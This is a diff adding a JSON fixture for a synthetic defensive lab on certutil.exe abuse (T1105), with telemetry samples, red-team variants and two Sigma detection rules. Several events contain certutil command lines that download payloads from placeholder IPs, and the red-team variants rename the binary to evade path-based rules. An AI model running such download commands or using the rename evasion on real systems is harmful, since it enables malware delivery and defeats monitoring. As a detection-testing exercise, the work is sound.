@@ -1,0 +1,162 @@
+{
+  "name": "certutil-t1105-lab",
+  "raw_threat": "Synthetic incident writeup (defensive lab scenario): On workstation ws-01.lab.internal, an adversary abused the signed Windows utility certutil.exe to download a second-stage payload over HTTP using command lines such as 'certutil.exe -urlcache -split -f http://198.51.100.25/payload.exe \\Temp\\payload.exe' and a '-verifyctl' variant retrieving from 'http://203.0.113.10/stage2.dll'. This is classic living-off-the-land download activity mapped to MITRE ATT&CK T1105 (Ingress Tool Transfer). To evade naive process-path rules, the binary may also be copied and renamed on disk (for example \\Users\\Public\\update-helper.exe or \\Users\\Public\\util-copy.exe) while retaining its PE OriginalFileName ('CertUtil.exe') and download flags. Detection rules must catch both standard and renamed certutil download invocations while avoiding false positives on legitimate certutil '-hashfile', '-store my', and '-decode' operations or unrelated administrative tools on srv-files-02.lab.internal.",
+  "source_type": "writeup",
+  "source_ref": "IR-2026-CERTUTIL-T1105",
+  "responses_json": {
+    "ingest": {
+      "title": "Certutil.exe abused for remote payload download (LOLBin, T1105)",
+      "summary": "Synthetic lab threat where certutil.exe is invoked with -urlcache or -verifyctl download flags to pull remote files over HTTP from RFC 5737 test hosts, including renamed-binary variants retaining OriginalFileName CertUtil.exe.",
+      "platforms": [
+        "windows"
+      ],
+      "attack_techniques": [
+        "T1105"
+      ],
+      "iocs": [
+        "http://198.51.100.25/payload.exe",
+        "http://203.0.113.10/stage2.dll",
+        "http://192.0.2.40/tool.bin"
+      ],
+      "references": [
+        "https://attack.mitre.org/techniques/T1105/"
+      ]
+    },
+    "extract": [
+      {
+        "id": "b1",
+        "description": "certutil.exe or a renamed copy launched with -urlcache or -verifyctl download flags pointing at a remote URL",
+        "attack_technique": "T1105",
+        "log_source": {
+          "category": "process_creation",
+          "product": "windows"
+        },
+        "telemetry_fields": [
+          "Image",
+          "OriginalFileName",
+          "CommandLine",
+          "ParentImage",
+          "Hostname"
+        ],
+        "rationale": "Download flags on a certificate management utility indicate living-off-the-land ingress tool transfer.",
+        "evidence": "inferred"
+      }
+    ],
+    "corpus": {
+      "positives": [
+        {
+          "Image": "\\SystemRoot\\System32\\certutil.exe",
+          "OriginalFileName": "CertUtil.exe",
+          "CommandLine": "certutil.exe -urlcache -split -f http://198.51.100.25/payload.exe \\Temp\\payload.exe",
+          "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+          "Hostname": "ws-01.lab.internal"
+        },
+        {
+          "Image": "\\SystemRoot\\System32\\certutil.exe",
+          "OriginalFileName": "CertUtil.exe",
+          "CommandLine": "certutil.exe -verifyctl -f -split http://203.0.113.10/stage2.dll \\Temp\\stage2.dll",
+          "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+          "Hostname": "ws-01.lab.internal"
+        },
+        {
+          "Image": "\\SystemRoot\\System32\\certutil.exe",
+          "OriginalFileName": "CertUtil.exe",
+          "CommandLine": "certutil -urlcache -f http://192.0.2.40/tool.bin \\ProgramData\\tool.bin",
+          "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+          "Hostname": "ws-02.lab.internal"
+        }
+      ],
+      "negatives": [
+        {
+          "Image": "\\SystemRoot\\System32\\certutil.exe",
+          "OriginalFileName": "CertUtil.exe",
+          "CommandLine": "certutil.exe -hashfile \\ProgramData\\pkg\\installer.msi SHA256",
+          "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+          "Hostname": "ws-01.lab.internal"
+        },
+        {
+          "Image": "\\SystemRoot\\System32\\certutil.exe",
+          "OriginalFileName": "CertUtil.exe",
+          "CommandLine": "certutil.exe -store my",
+          "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+          "Hostname": "ws-01.lab.internal"
+        },
+        {
+          "Image": "\\SystemRoot\\System32\\certutil.exe",
+          "OriginalFileName": "CertUtil.exe",
+          "CommandLine": "certutil.exe -decode \\Temp\\cert.b64 \\Temp\\cert.der",
+          "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+          "Hostname": "ws-02.lab.internal"
+        },
+        {
+          "Image": "\\SystemRoot\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "OriginalFileName": "PowerShell.EXE",
+          "CommandLine": "powershell.exe -Command Invoke-WebRequest http://192.0.2.15/pkg/app.msi -OutFile \\Temp\\app.msi",
+          "ParentImage": "\\SystemRoot\\System32\\services.exe",
+          "Hostname": "srv-files-02.lab.internal"
+        }
+      ],
+      "notes": "Synthetic negatives cover benign certutil hashing, store inspection, and base64 decoding plus an unrelated PowerShell download on srv-files-02.lab.internal."
+    },
+    "red_team_r1": [
+      {
+        "id": "rt-rename-update-helper",
+        "mutation_class": "renamed-lolbin",
+        "severity": "high",
+        "description": "certutil.exe copied to \\Users\\Public\\update-helper.exe and executed with -urlcache -split -f, bypassing Image-path anchoring while retaining OriginalFileName CertUtil.exe.",
+        "event": {
+          "Image": "\\Users\\Public\\update-helper.exe",
+          "OriginalFileName": "CertUtil.exe",
+          "CommandLine": "update-helper.exe -urlcache -split -f http://198.51.100.25/payload.exe \\Temp\\payload.exe",
+          "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+          "Hostname": "ws-01.lab.internal"
+        }
+      },
+      {
+        "id": "rt-rename-util-copy",
+        "mutation_class": "renamed-lolbin",
+        "severity": "high",
+        "description": "certutil.exe copied to \\Users\\Public\\util-copy.exe and executed with -verifyctl -f -split, bypassing Image-path anchoring while retaining OriginalFileName CertUtil.exe.",
+        "event": {
+          "Image": "\\Users\\Public\\util-copy.exe",
+          "OriginalFileName": "CertUtil.exe",
+          "CommandLine": "util-copy.exe -verifyctl -f -split http://203.0.113.10/stage2.dll \\Temp\\stage2.dll",
+          "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+          "Hostname": "ws-02.lab.internal"
+        }
+      }
+    ],
+    "red_team_r2": [
+      {
+        "id": "rt-rename-update-helper-r2",
+        "mutation_class": "renamed-lolbin",
+        "severity": "high",
+        "description": "Re-test renamed update-helper.exe -urlcache invocation against the hardened v2 rule.",
+        "event": {
+          "Image": "\\Users\\Public\\update-helper.exe",
+          "OriginalFileName": "CertUtil.exe",
+          "CommandLine": "update-helper.exe -urlcache -split -f http://198.51.100.25/payload.exe \\Temp\\payload.exe",
+          "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+          "Hostname": "ws-01.lab.internal"
+        }
+      },
+      {
+        "id": "rt-rename-util-copy-r2",
+        "mutation_class": "renamed-lolbin",
+        "severity": "high",
+        "description": "Re-test renamed util-copy.exe -verifyctl invocation against the hardened v2 rule.",
+        "event": {
+          "Image": "\\Users\\Public\\util-copy.exe",
+          "OriginalFileName": "CertUtil.exe",
+          "CommandLine": "util-copy.exe -verifyctl -f -split http://203.0.113.10/stage2.dll \\Temp\\stage2.dll",
+          "ParentImage": "\\SystemRoot\\System32\\cmd.exe",
+          "Hostname": "ws-02.lab.internal"
+        }
+      }
+    ]
+  },
+  "responses_text": {
+    "author": "```yaml\ntitle: Certutil Remote File Download (T1105)\nid: certutil-urlcache-download-v1\nstatus: experimental\ndescription: Detects certutil.exe invoked with remote download flags (-urlcache or -verifyctl). Intentionally brittle because it anchors only on the Image path.\nreferences:\n  - https://attack.mitre.org/techniques/T1105/\nlogsource:\n  category: process_creation\n  product: windows\nlevel: high\ndetection:\n  selection_img:\n    Image|endswith: '\\certutil.exe'\n  selection_flags:\n    CommandLine|contains:\n      - '-urlcache'\n      - '-verifyctl'\n  condition: selection_img and selection_flags\nfalsepositives:\n  - Rare administrative CRL or certificate retrieval\ntags:\n  - attack.command_and_control\n  - attack.t1105\n```",
+    "author_r2": "```yaml\ntitle: Certutil Remote File Download Rename-Resistant (T1105)\nid: certutil-download-origfilename-v2\nstatus: experimental\ndescription: Detects certutil download flags anchored on PE OriginalFileName so on-disk binary renames cannot evade detection.\nreferences:\n  - https://attack.mitre.org/techniques/T1105/\nlogsource:\n  category: process_creation\n  product: windows\nlevel: high\ndetection:\n  selection_tool:\n    OriginalFileName: 'CertUtil.exe'\n  selection_flags:\n    CommandLine|contains:\n      - '-urlcache'\n      - '-verifyctl'\n  condition: selection_tool and selection_flags\nfalsepositives:\n  - Rare administrative CRL or certificate retrieval\ntags:\n  - attack.command_and_control\n  - attack.t1105\n```"
+  }
+}
